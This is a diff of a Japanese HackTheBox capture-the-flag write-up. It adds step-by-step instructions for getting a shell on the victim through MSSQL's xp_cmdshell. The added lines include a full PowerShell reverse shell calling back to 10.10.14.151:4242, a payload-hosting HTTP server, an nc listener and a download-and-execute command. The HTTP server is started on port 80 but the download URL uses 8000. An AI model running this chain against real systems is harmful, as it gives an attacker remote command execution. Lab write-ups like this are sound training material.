@@ -220,17 +220,33 @@ Victim(HTBマシン)側で下記を実行して、シェルをダウンロード
 
 ReverseShellファイルは、[Reverse Shell Cheat Sheet](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)から拝借する。 今回はpowershellを使う。
 
-```rev.ps1```
+1. Attacker側PCに```rev.ps1```として下記を保存しておく。
+1行目のIPアドレスはAttacker側PCのもの、ポート番号4242はVictim側がAttacker側に接続する際に用いるモノ。
 ```text
-$client = New-Object System.Net.Sockets.TCPClient('10.0.0.1',4242);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
+$client = New-Object System.Net.Sockets.TCPClient("10.10.14.151",4242);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + "# ";$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()
 ```
 
+2. Attacker側PCにHTTPサーバを立てる
+```rev.ps1```をVictimにダウンロードしてもらう必要があるため、サーバを立てておく。
+```text
+$ ls
+rev.ps1
+
+$ sudo python3 -m http.server 80
+```
+
+3. Attacker側PCにReverseShellの受信ポートでListen
+```text
+$ nc -lnvp 4242
+```
+
+4. Victim側からファイルをダウンロードさせる
+ReverseShellが実行され、Attacker側PCの4242ポートに接続しに行く。
 ```text
 SQL> EXEC xp_cmdshell 'echo IEX(New-Object Net.WebClient).DownloadString("http://10.10.14.151:8000/rev.ps1") | powershell -noprofile'
 ```
 
-
-
+5. 
 
 
 
